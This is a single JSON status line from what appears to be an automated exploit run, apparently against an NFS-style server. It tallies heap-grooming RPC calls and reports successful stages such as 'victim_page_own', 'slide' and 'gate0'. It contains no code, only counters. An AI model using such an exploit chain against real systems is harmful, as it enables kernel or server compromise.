+ 115.22s [J] {"arms": 6, "boot": "i13", "kind": "done", "march_budget": 256, "marks": 126, "mode": "endgame", "probes": 5166, "rc": 1, "rpc": {"arm1": 6, "arm2": 6, "blob0x60": 1, "create_session": 1, "create_v1_0": 1, "create_v2_0": 1, "create_victim": 1, "disarm": 123, "disarm2": 6, "exchange_id": 1, "export_fh": 1, "fill": 512, "fillprobe": 252, "forge": 4, "freeP": 1, "gate0": 1, "gate0_arm1": 1, "gate0_arm2": 1, "gate_name": 1, "guard": 3, "lookup_fh": 1, "map0": 3, "map_disarm": 3, "mark": 126, "prime": 126, "probe": 5166, "reclaim_complete": 1, "reprime": 41, "sacrifice": 3, "sacrifice_destroy": 3, "vfy": 2}, "stages": [{"ok": true, "stage": "victim_page_own"}, {"ok": true, "stage": "slide"}, {"ok": true, "stage": "vehicle_v1"}, {"ok": true, "stage": "vehicle_v2"}, {"ok": true, "stage": "gate0"}], "strict_march": true, "t": 115.216}
